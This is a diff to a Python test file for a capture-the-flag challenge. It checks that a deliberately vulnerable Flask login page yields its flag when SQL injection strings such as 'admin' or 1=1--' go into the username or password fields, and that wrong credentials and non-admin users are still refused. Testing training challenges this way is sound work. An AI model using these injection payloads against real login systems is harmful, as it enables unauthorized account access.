@@ -45,17 +45,38 @@ def built_artifacts():
 # ------------------------------------------------------------------ S3
 def test_s3_quick_injection_sqli():
     from challenges.spades.quick_injection import app as mod
+    for payload in ("admin' or 1=1--", "admin' or 1=1 --"):
+        client = mod.app.test_client()
+        res = client.post(
+            "/login",
+            data={"username": payload, "password": "whatever"},
+            follow_redirects=True,
+        )
+        assert res.status_code == 200
+        assert F.FLAGS["S3"] in res.get_data(as_text=True)
+
+    # Password-field injection with the real admin username also works.
     client = mod.app.test_client()
     res = client.post(
         "/login",
-        data={"username": "admin' -- ", "password": "whatever"},
+        data={"username": "admin", "password": "' OR 1=1 --"},
         follow_redirects=True,
     )
     assert res.status_code == 200
     assert F.FLAGS["S3"] in res.get_data(as_text=True)
+
+    # An existing non-admin account cannot view the admin page.
+    alice = mod.app.test_client()
+    res = alice.post(
+        "/login", data={"username": "alice", "password": "alicepw"},
+        follow_redirects=True,
+    )
+    assert res.status_code == 403
+    assert F.FLAGS["S3"] not in res.get_data(as_text=True)
+
     # Normal wrong creds still rejected.
-    res = client.post(
-        "/login", data={"username": "alice", "password": "nope"},
+    res = mod.app.test_client().post(
+        "/login", data={"username": "admin", "password": "nope"},
         follow_redirects=True,
     )
     assert F.FLAGS["S3"] not in res.get_data(as_text=True)
